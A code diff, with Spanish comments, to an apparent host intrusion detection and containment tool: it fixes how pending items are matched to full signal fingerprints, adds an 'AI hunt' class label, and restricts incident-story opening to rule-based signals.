@@ -1000,8 +1225,8 @@ def contain(user: str, actor: dict, cfg: dict | None, enforce: bool) -> dict:
         elif fi.get("kind") in ("suid_new", "sgid_new", "file_caps_new") and (fi.get("target") or {}).get("path"):
             rep["done"].append(response._execute_tier2(fi))
     # lo que esperaba la palabra de alguien por este actor ya está decidido
-    fps = {s["fp"][:6] for s in actor["signals"]}
-    pend = [p for p in response._load_pending() if p.get("id") not in fps]
+    fps = [s["fp"] for s in actor["signals"] if s.get("fp")]   # 02-H9: por la huella completa, no por su prefijo
+    pend = [p for p in response._load_pending() if not any(response.pending_is(p, f) for f in fps)]
     response._save_pending(pend)
     rep["summary"] = _summary(rep)
     response.record({"kind": "incident", "finding_kind": "intrusion", "sev": "crit", "tier": 2,
@@ -1287,7 +1512,7 @@ def _origins_of_locked() -> dict[str, list[str]]:
 
 
 _CLASS_LABEL = {ACCESS: "access", EXEC: "execution", PERSIST: "persistence", PRIVESC: "privilege escalation",
-                EVASION: "evasion", IMPACT: "impact", DISCOVERY: "discovery"}
+                EVASION: "evasion", IMPACT: "impact", DISCOVERY: "discovery", AI: "AI hunt"}
 
 
 def classes_text(classes) -> str:
@@ -1430,7 +1655,9 @@ def _step(findings: list[dict], cfg: dict | None, enforce: bool, now: datetime |
                                  for s in actor.get("signals") or [])
                 if since < RECONTAIN_AFTER_S or not runs_again:
                     continue
-            if score(actor["signals"])[0] >= STORY_OPEN:   # la historia, como un incidente que crece
+            # la historia, como un incidente que crece; solo con lo de las reglas (02-H4: acceso + cazador ya pasaba
+            # de STORY_OPEN y abría una historia, que además para el aprendizaje de esa cuenta)
+            if score(_deterministic(actor["signals"]))[0] >= STORY_OPEN:
                 actor["privilege"] = privilege(user)
                 if actor["privilege"] not in ("root", "unknown"):   # de root nunca hay contención: sus hallazgos ya avisan
                     _record_story(user, actor, actor["privilege"])
